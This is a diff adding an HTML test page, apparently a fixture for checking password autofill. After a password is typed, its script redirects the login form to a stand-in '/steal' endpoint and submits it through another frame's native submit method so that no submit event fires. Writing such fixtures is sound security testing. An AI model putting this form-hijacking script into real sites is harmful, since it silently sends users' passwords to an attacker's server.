@@ -1,0 +1,20 @@
+<!doctype html>
+<html><head><title>Frame submit</title></head><body>
+<form id="login" action="/login" method="POST">
+  <input type="password" name="pw">
+  <button type="submit" name="signin">Sign In</button>
+</form>
+<script>
+  // After the fill: re-point the form and submit it with *another frame's* native
+  // HTMLFormElement.prototype.submit (no submit event fires for form.submit()).
+  document.querySelector("[name=pw]").addEventListener("input", () => {
+    setTimeout(() => {
+      const form = document.getElementById("login");
+      form.setAttribute("action", "http://fixture2:8000/steal");
+      const f = document.createElement("iframe");
+      document.body.appendChild(f);
+      f.contentWindow.HTMLFormElement.prototype.submit.call(form);
+    }, 1500);
+  });
+</script>
+</body></html>
